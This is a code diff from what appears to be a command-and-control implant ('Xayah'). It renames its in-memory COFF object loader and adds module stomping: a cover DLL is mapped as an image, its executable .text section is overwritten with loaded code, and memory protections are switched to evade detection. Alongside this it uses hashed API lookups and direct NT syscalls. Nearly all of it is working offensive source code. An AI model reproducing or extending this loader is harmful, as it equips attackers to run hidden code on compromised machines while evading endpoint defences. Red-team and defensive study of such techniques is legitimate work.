@@ -1,13 +1,15 @@
 #include <Xayah.h>
-#include <CoffeeLdr.h>
+#include <ScoffLdr.h>
 #include <Syscall.h>
 #include <Win32.h>
 #include <Hashes.h>
+#include <Strings.h>
 #include <Package.h>
 #include <Transport.h>
 #include <Tasks.h>
 #include <Memory.h>
 #include <Debug.h>
+#include <Crypt.h>
 
 
 /* Win64 */
@@ -20,7 +22,7 @@
 
 #include <stdarg.h>
 
-/* DJB2 (same as CobaltStrike / Jhin CoffeeLdr). NOT Xayah HashStringA. */
+/* DJB2 (same as CobaltStrike / Jhin CoffeeLdr symbol hashing). NOT Xayah HashStringA. */
 static XAYAH ULONG CoffHash( LPVOID String, UINT_PTR Length )
 {
     ULONG  Hash = 5381;
@@ -46,62 +48,167 @@ static XAYAH ULONG CoffHash( LPVOID String, UINT_PTR Length )
     return Hash;
 }
 
-XAYAH VOID CoffeeSymbolNotFound(
+XAYAH VOID ScoffSymbolNotFound(
     IN PCHAR Symbol
 );
 
-XAYAH BOOL CoffeeProcessSections(
-    IN PCOFFEE Coffee
+XAYAH BOOL ScoffProcessSections(
+    IN PSCOFFEE Coffee
 );
 
-XAYAH BOOL CoffeeCleanup(
-    IN PCOFFEE Coffee
+XAYAH BOOL ScoffCleanup(
+    IN PSCOFFEE Coffee
 );
 
-XAYAH BOOL CoffeeExecuteFunction(
-    IN PCOFFEE Coffee,
+XAYAH BOOL ScoffExecuteFunction(
+    IN PSCOFFEE Coffee,
     IN PCHAR   Function,
     IN PVOID   Argument,
     IN SIZE_T  Size
 );
 
-XAYAH DWORD CoffeeLdr(
+/* Try SEC_IMAGE map of cover DLL and use .text as RW image base. */
+static XAYAH BOOL ScoffTryStomp( PSCOFFEE Coffee )
+{
+    NAMESPACE_XAYAH
+
+    typedef HANDLE (WINAPI *FN_CreateFileA)(LPCSTR, DWORD, DWORD, LPVOID, DWORD, DWORD, HANDLE);
+    typedef HANDLE (WINAPI *FN_CreateFileMappingA)(HANDLE, LPVOID, DWORD, DWORD, DWORD, LPCSTR);
+    typedef LPVOID (WINAPI *FN_MapViewOfFile)(HANDLE, DWORD, DWORD, DWORD, SIZE_T);
+    typedef BOOL   (WINAPI *FN_UnmapViewOfFile)(LPCVOID);
+
+    FN_CreateFileA        pCreateFile;
+    FN_CreateFileMappingA pCreateMap;
+    FN_MapViewOfFile      pMapView;
+    FN_NtProtectVirtualMemory pProt;
+    PCHAR  Path = NULL;
+    HANDLE hFile = INVALID_HANDLE_VALUE;
+    HANDLE hMap  = NULL;
+    PBYTE  View  = NULL;
+    PIMAGE_DOS_HEADER dos;
+    PIMAGE_NT_HEADERS nt;
+    PIMAGE_SECTION_HEADER sh;
+    WORD i;
+    PBYTE text = NULL;
+    SIZE_T textSz = 0;
+    ULONG old = 0;
+    PVOID protBase;
+    SIZE_T protSz;
+
+    pCreateFile = (FN_CreateFileA)LdrFunction( Instance->Modules.Kernel32, HASH_CREATEFILEA );
+    pCreateMap  = (FN_CreateFileMappingA)LdrFunction( Instance->Modules.Kernel32, HASH_CREATEFILEMAPPINGA );
+    pMapView    = (FN_MapViewOfFile)LdrFunction( Instance->Modules.Kernel32, HASH_MAPVIEWOFFILE );
+    pProt       = (FN_NtProtectVirtualMemory)Instance->Win32.NtProtectDirect;
+    if ( ! pProt )
+        pProt = (FN_NtProtectVirtualMemory)LdrFunction(
+            Instance->Modules.Ntdll, HASH_NTPROTECTVIRTUALMEM );
+
+    if ( ! pCreateFile || ! pCreateMap || ! pMapView || ! pProt || ! Instance->Win32.CloseHandle )
+        return FALSE;
+
+    Path = XStrDup( XS_STOMP_PATH );
+    if ( ! Path ) return FALSE;
+
+    hFile = pCreateFile( Path, GENERIC_READ, FILE_SHARE_READ, NULL,
+                         OPEN_EXISTING, 0, NULL );
+    RtlSecureZeroMemory( Path, StringLengthA( Path ) );
+    NtHeapFree( Path );
+    Path = NULL;
+    if ( hFile == INVALID_HANDLE_VALUE || hFile == NULL )
+        return FALSE;
+
+    hMap = pCreateMap( hFile, NULL, PAGE_READONLY | SEC_IMAGE, 0, 0, NULL );
+    if ( ! hMap ) {
+        Instance->Win32.CloseHandle( hFile );
+        return FALSE;
+    }
+
+    View = (PBYTE)pMapView( hMap, FILE_MAP_READ, 0, 0, 0 );
+    if ( ! View ) {
+        Instance->Win32.CloseHandle( hMap );
+        Instance->Win32.CloseHandle( hFile );
+        return FALSE;
+    }
+
+    dos = (PIMAGE_DOS_HEADER)View;
+    if ( dos->e_magic != IMAGE_DOS_SIGNATURE ) goto fail;
+    nt = (PIMAGE_NT_HEADERS)( View + dos->e_lfanew );
+    if ( nt->Signature != IMAGE_NT_SIGNATURE ) goto fail;
+
+    sh = IMAGE_FIRST_SECTION( nt );
+    for ( i = 0; i < nt->FileHeader.NumberOfSections; i++ ) {
+        if ( sh[ i ].Characteristics & IMAGE_SCN_MEM_EXECUTE ) {
+            text = View + sh[ i ].VirtualAddress;
+            textSz = sh[ i ].Misc.VirtualSize ? sh[ i ].Misc.VirtualSize
+                                              : sh[ i ].SizeOfRawData;
+            break;
+        }
+    }
+    if ( ! text || textSz < Coffee->Memory.Length ) goto fail;
+
+    protBase = text;
+    protSz   = Coffee->Memory.Length;
+    if ( ! NT_SUCCESS( pProt( NtCurrentProcess(), &protBase, &protSz,
+                              PAGE_READWRITE, &old ) ) )
+        goto fail;
+
+    Coffee->SecFile  = hFile;
+    Coffee->SecMapH  = hMap;
+    Coffee->SecView  = View;
+    Coffee->Stomped  = TRUE;
+    Coffee->Memory.Original = text;
+    return TRUE;
+
+fail:
+    {
+        FN_UnmapViewOfFile pUnmap =
+            (FN_UnmapViewOfFile)LdrFunction( Instance->Modules.Kernel32, HASH_UNMAPVIEWOFFILE );
+        if ( View && pUnmap ) pUnmap( View );
+        if ( hMap ) Instance->Win32.CloseHandle( hMap );
+        if ( hFile && hFile != INVALID_HANDLE_VALUE )
+            Instance->Win32.CloseHandle( hFile );
+    }
+    return FALSE;
+}
+
+XAYAH DWORD ScoffLdr(
     IN PCHAR  EntryName,
-    IN PVOID  CoffeeData,
-    IN SIZE_T CoffeeSize,
+    IN PVOID  ObjectData,
+    IN SIZE_T ObjectSize,
     IN PVOID  ArgData,
     IN SIZE_T ArgSize
 ) {
     NAMESPACE_XAYAH
 
-    COFFEE   Coffee   = { 0 };
+    SCOFFEE   Coffee   = { 0 };
     PVOID    SecPtr   = NULL;
     SIZE_T   SecSze   = 0;
     DWORD    Status   = 0;
     NTSTATUS NtStatus = STATUS_SUCCESS;
     DWORD    SecCnt   = 0;
 
-    if ( ! CoffeeData || CoffeeSize < sizeof(COFF_FILE_HEADER) ) {
-        TransmitOutput( XAYAH_CB_ERROR, "coff: empty/short", 17 );
+    if ( ! ObjectData || ObjectSize < sizeof(COFF_FILE_HEADER) ) {
+        TransmitOutput( XAYAH_CB_ERROR, "scoff: empty/short", 18 );
         return 1;
     }
 
-    Coffee.Data     = CoffeeData;
-    Coffee.DataSize = CoffeeSize;
+    Coffee.Data     = ObjectData;
+    Coffee.DataSize = ObjectSize;
     Coffee.Header   = (PCOFF_FILE_HEADER)Coffee.Data;
+    Coffee.SecFile  = INVALID_HANDLE_VALUE;
 
     if ( Coffee.Header->Machine != MACHINETYPE_AMD64 ) {
-        TransmitOutput( XAYAH_CB_ERROR, "coff: bad machine", 17 );
+        TransmitOutput( XAYAH_CB_ERROR, "scoff: bad machine", 18 );
         return 1;
     }
     if ( Coffee.Header->NumberOfSections == 0 || Coffee.Header->NumberOfSections > 96 ) {
-        TransmitOutput( XAYAH_CB_ERROR, "coff: bad sections", 18 );
+        TransmitOutput( XAYAH_CB_ERROR, "scoff: bad sections", 19 );
         return 1;
     }
     if ( Coffee.Header->PointerToSymbolTable == 0 ||
-         Coffee.Header->PointerToSymbolTable >= CoffeeSize ||
+         Coffee.Header->PointerToSymbolTable >= ObjectSize ||
          Coffee.Header->NumberOfSymbols == 0 ) {
-        TransmitOutput( XAYAH_CB_ERROR, "coff: bad symtab", 16 );
+        TransmitOutput( XAYAH_CB_ERROR, "scoff: bad symtab", 17 );
         return 1;
     }
 
@@ -114,6 +221,8 @@ XAYAH DWORD CoffeeLdr(
         Coffee.Memory.Length += Coffee.Section->SizeOfRawData + 0x1000;
     }
 
+    /* Prefer SEC_IMAGE stomp (Scoff); private RW fallback. Never alloc RWX. */
+    if ( ! ScoffTryStomp( &Coffee ) )
     {
         FN_NtAllocateVirtualMemory pAlloc =
             (FN_NtAllocateVirtualMemory)Instance->Win32.NtAllocateDirect;
@@ -127,9 +236,10 @@ XAYAH DWORD CoffeeLdr(
                     &Coffee.Memory.Length,
                     MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE ) ) )
         {
-            TransmitOutput( XAYAH_CB_ERROR, "coff: alloc failed", 18 );
+            TransmitOutput( XAYAH_CB_ERROR, "scoff: alloc failed", 19 );
             return 1;
         }
+        Coffee.Stomped = FALSE;
     }
 
     Coffee.Memory.Buffer = Coffee.Memory.Original;
@@ -161,32 +271,32 @@ XAYAH DWORD CoffeeLdr(
     }
 
     Coffee.Symbol = C_PTR( U_PTR( Coffee.Data ) + Coffee.Header->PointerToSymbolTable );
-    if ( ! CoffeeProcessSections( &Coffee ) )
+    if ( ! ScoffProcessSections( &Coffee ) )
     {
-        TransmitOutput( XAYAH_CB_ERROR, "coff: reloc failed", 18 );
+        TransmitOutput( XAYAH_CB_ERROR, "scoff: reloc failed", 19 );
         Status = 1;
         goto CLEANUP;
     }
 
-    if ( ! CoffeeExecuteFunction( &Coffee, EntryName, ArgData, ArgSize ) )
+    if ( ! ScoffExecuteFunction( &Coffee, EntryName, ArgData, ArgSize ) )
     {
-        TransmitOutput( XAYAH_CB_ERROR, "coff: entry failed", 18 );
+        TransmitOutput( XAYAH_CB_ERROR, "scoff: entry failed", 19 );
         Status = 1;
         goto CLEANUP;
     }
 
 CLEANUP:
-    CoffeeCleanup( &Coffee );
+    ScoffCleanup( &Coffee );
     return Status;
 }
 
-XAYAH VOID CoffeeSymbolNotFound(
+XAYAH VOID ScoffSymbolNotFound(
     IN PCHAR Symbol
 ) {
     TransmitOutput( XAYAH_CB_ERROR, Symbol, (INT)StringLengthA( Symbol ) );
 }
 
-XAYAH PVOID CoffeeProcessSymbol(
+XAYAH PVOID ScoffProcessSymbol(
     IN LPSTR Symbol
 ) {
     NAMESPACE_XAYAH
@@ -376,13 +486,13 @@ XAYAH PVOID CoffeeProcessSymbol(
     return FuncAddr;
 
 SymbolNotFound:
-    CoffeeSymbolNotFound( Symbol );
+    ScoffSymbolNotFound( Symbol );
 
     return FuncAddr;
 }
 
-XAYAH BOOL CoffeeExecuteFunction(
-    IN PCOFFEE Coffee,
+XAYAH BOOL ScoffExecuteFunction(
+    IN PSCOFFEE Coffee,
     IN PCHAR   Function,
     IN PVOID   Argument,
     IN SIZE_T  Size
@@ -425,6 +535,13 @@ XAYAH BOOL CoffeeExecuteFunction(
                     pProt = (FN_NtProtectVirtualMemory)LdrFunction(
                         Instance->Modules.Ntdll, HASH_NTPROTECTVIRTUALMEM );
 
+                /* Stomp: RX the whole stomped span (GOT lives inside .text).
+                 * Private: RX only the entry section (data stays writable). */
+                if ( Coffee->Stomped ) {
+                    ProtBase = Coffee->Memory.Original;
+                    ProtSize = Coffee->Memory.Length;
+                }
+
                 if ( pProt && NT_SUCCESS( pProt(
                         NtCurrentProcess(), &ProtBase, &ProtSize,
                         PAGE_EXECUTE_READ, &OldProtect ) ) )
@@ -434,7 +551,7 @@ XAYAH BOOL CoffeeExecuteFunction(
                 }
                 else
                 {
-                    TransmitOutput( XAYAH_CB_ERROR, "coff: protect failed", 20 );
+                    TransmitOutput( XAYAH_CB_ERROR, "scoff: protect failed", 21 );
                     return FALSE;
                 }
             }
@@ -445,13 +562,13 @@ XAYAH BOOL CoffeeExecuteFunction(
     }
 
     if ( ! Success )
-        CoffeeSymbolNotFound( Function );
+        ScoffSymbolNotFound( Function );
 
     return Success;
 }
 
-XAYAH BOOL CoffeeCleanup(
-    IN PCOFFEE Coffee
+XAYAH BOOL ScoffCleanup(
+    IN PSCOFFEE Coffee
 ) {
     NAMESPACE_XAYAH
 
@@ -459,20 +576,50 @@ XAYAH BOOL CoffeeCleanup(
     SIZE_T Sz         = Coffee->Memory.Length;
     PVOID  Base       = Coffee->Memory.Original;
 
-    if ( ! Base )
-        return TRUE;
+    typedef BOOL (WINAPI *FN_UnmapViewOfFile)(LPCVOID);
+    FN_UnmapViewOfFile pUnmap = NULL;
 
+    if ( Coffee->Memory.Original && Coffee->Memory.Length )
     {
         FN_NtProtectVirtualMemory pProt =
             (FN_NtProtectVirtualMemory)Instance->Win32.NtProtectDirect;
-        FN_NtFreeVirtualMemory pFree =
-            (FN_NtFreeVirtualMemory)Instance->Win32.NtFreeDirect;
+        if ( ! pProt )
+            pProt = (FN_NtProtectVirtualMemory)LdrFunction(
+                Instance->Modules.Ntdll, HASH_NTPROTECTVIRTUALMEM );
 
+        Base = Coffee->Memory.Original;
+        Sz   = Coffee->Memory.Length;
         if ( pProt )
             pProt( NtCurrentProcess(), &Base, &Sz, PAGE_READWRITE, &OldProtect );
 
-        if ( Coffee->Memory.Original && Coffee->Memory.Length )
-            MemSet( Coffee->Memory.Original, 0, Coffee->Memory.Length );
+        MemSet( Coffee->Memory.Original, 0, Coffee->Memory.Length );
+    }
+
+    if ( Coffee->Stomped )
+    {
+        /* Unmap drops COW pages; no sticky SharedOriginal in a LDR module. */
+        pUnmap = (FN_UnmapViewOfFile)LdrFunction(
+            Instance->Modules.Kernel32, HASH_UNMAPVIEWOFFILE );
+        if ( Coffee->SecView && pUnmap )
+            pUnmap( Coffee->SecView );
+        if ( Coffee->SecMapH && Instance->Win32.CloseHandle )
+            Instance->Win32.CloseHandle( Coffee->SecMapH );
+        if ( Coffee->SecFile && Coffee->SecFile != INVALID_HANDLE_VALUE &&
+             Instance->Win32.CloseHandle )
+            Instance->Win32.CloseHandle( Coffee->SecFile );
+
+        Coffee->SecView  = NULL;
+        Coffee->SecMapH  = NULL;
+        Coffee->SecFile  = INVALID_HANDLE_VALUE;
+        Coffee->Stomped  = FALSE;
+    }
+    else if ( Coffee->Memory.Original )
+    {
+        FN_NtFreeVirtualMemory pFree =
+            (FN_NtFreeVirtualMemory)Instance->Win32.NtFreeDirect;
+        if ( ! pFree )
+            pFree = (FN_NtFreeVirtualMemory)LdrFunction(
+                Instance->Modules.Ntdll, HASH_NTFREEVIRTUALMEMORY );
 
         Sz   = 0;
         Base = Coffee->Memory.Original;
@@ -486,8 +633,8 @@ XAYAH BOOL CoffeeCleanup(
 }
 
 /* Process sections relocation and symbols */
-XAYAH BOOL CoffeeProcessSections(
-    IN PCOFFEE Coffee
+XAYAH BOOL ScoffProcessSections(
+    IN PSCOFFEE Coffee
 ) {
     UINT32 Symbol     = 0;
     PVOID  SymString  = NULL;
@@ -547,7 +694,7 @@ XAYAH BOOL CoffeeProcessSections(
 
                 Symbol    = Coffee->Symbol[ Coffee->Reloc->SymbolTableIndex ].First.Value[ 1 ];
                 SymString = ( ( PCHAR ) ( Coffee->Symbol + Coffee->Header->NumberOfSymbols ) ) + Symbol;
-                FuncPtr   = CoffeeProcessSymbol( SymString );
+                FuncPtr   = ScoffProcessSymbol( SymString );
 
                 if ( ! FuncPtr )
                 {
